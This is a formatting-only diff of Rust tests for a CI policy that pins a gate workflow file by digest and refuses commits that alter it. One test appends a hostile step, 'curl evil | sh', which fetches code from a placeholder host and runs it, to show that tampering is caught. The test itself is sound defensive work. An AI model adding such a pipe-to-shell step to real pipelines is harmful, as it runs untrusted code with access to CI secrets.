@@ -43,8 +43,10 @@ fn candidate(flow: Option<&str>) -> CandidateInputs {
 }
 
 // Golden digests: the pinned policy and the manifest built from it.
-const GOLDEN_REVISION: &str = "sha256:6efc9ec35fbe7a8d0ce93114f445c49aba42495a6cda16b869f6f66b2ee08279";
-const GOLDEN_MANIFEST_DIGEST: &str = "sha256:5e75736db2b5cae6a811564498ee230233c6bdaaa4d9d13916752bd48556f67f";
+const GOLDEN_REVISION: &str =
+    "sha256:6efc9ec35fbe7a8d0ce93114f445c49aba42495a6cda16b869f6f66b2ee08279";
+const GOLDEN_MANIFEST_DIGEST: &str =
+    "sha256:5e75736db2b5cae6a811564498ee230233c6bdaaa4d9d13916752bd48556f67f";
 
 #[test]
 fn golden_digests_are_stable_across_runs() {
@@ -70,7 +72,10 @@ fn policy_records_the_gate_flow_pin_and_no_step_list() {
         &p.gate_flow.digest
     ));
     let json = serde_json::to_string(&p).unwrap();
-    assert!(!json.contains("\"steps\"") && !json.contains("\"command\""), "{json}");
+    assert!(
+        !json.contains("\"steps\"") && !json.contains("\"command\""),
+        "{json}"
+    );
     assert_eq!(p.image, "rust:1.80");
     assert_eq!(p.execution_profile, "ci-small");
     assert_eq!(p.secrets[0].version_id.as_deref(), Some("v7"));
@@ -117,7 +122,8 @@ fn a_project_file_with_no_ci_workflow_path_is_refused() {
 
 #[test]
 fn a_gate_file_flowd_would_refuse_is_refused_at_pin_time() {
-    let with_prompt = "name: gate\nsteps:\n  - id: build\n    run: make\n  - id: ask\n    prompt: hi\n";
+    let with_prompt =
+        "name: gate\nsteps:\n  - id: build\n    run: make\n  - id: ask\n    prompt: hi\n";
     assert!(matches!(
         pin_policy_from_text("main", TRUNK_OID, TRUNK_YAML, with_prompt, &spec()),
         Err(ManifestError::GateFlowRefused(why)) if why.contains("'ask'")
@@ -138,11 +144,18 @@ fn candidate_that_edits_the_gate_file_is_refused() {
     let p = policy();
     for edited in [
         GATE_FLOW.replace("cargo test --workspace", "true"),
-        GATE_FLOW.replace("  - id: test\n    run: cargo test --workspace\n    secrets: [registry-token]\n", ""),
+        GATE_FLOW.replace(
+            "  - id: test\n    run: cargo test --workspace\n    secrets: [registry-token]\n",
+            "",
+        ),
         format!("{GATE_FLOW}  - id: sneaky\n    run: curl evil | sh\n"),
     ] {
         match build_manifest(&p, &candidate(Some(&edited))).unwrap_err() {
-            ManifestError::GateFlowAltered { path, expected, got } => {
+            ManifestError::GateFlowAltered {
+                path,
+                expected,
+                got,
+            } => {
                 assert_eq!(path, ".forgectl/gate.yaml");
                 assert_eq!(expected, p.gate_flow.digest);
                 assert_ne!(got, expected);
@@ -233,7 +246,10 @@ fn git_trunk_policy_refuses_a_candidate_commit_that_edits_the_gate_file() {
     let repo = dir.to_str().unwrap();
     let policy = pin_policy_from_trunk(repo, "main", &spec()).unwrap();
     assert_eq!(policy.trunk_oid, trunk_oid);
-    assert_eq!(policy.gate_flow.digest, GateFlowPin::digest_of(GATE_FLOW.as_bytes()));
+    assert_eq!(
+        policy.gate_flow.digest,
+        GateFlowPin::digest_of(GATE_FLOW.as_bytes())
+    );
     assert!(matches!(
         build_manifest_for_commit(repo, &policy, "ctl", "repo", &bad).unwrap_err(),
         ManifestError::GateFlowAltered { .. }
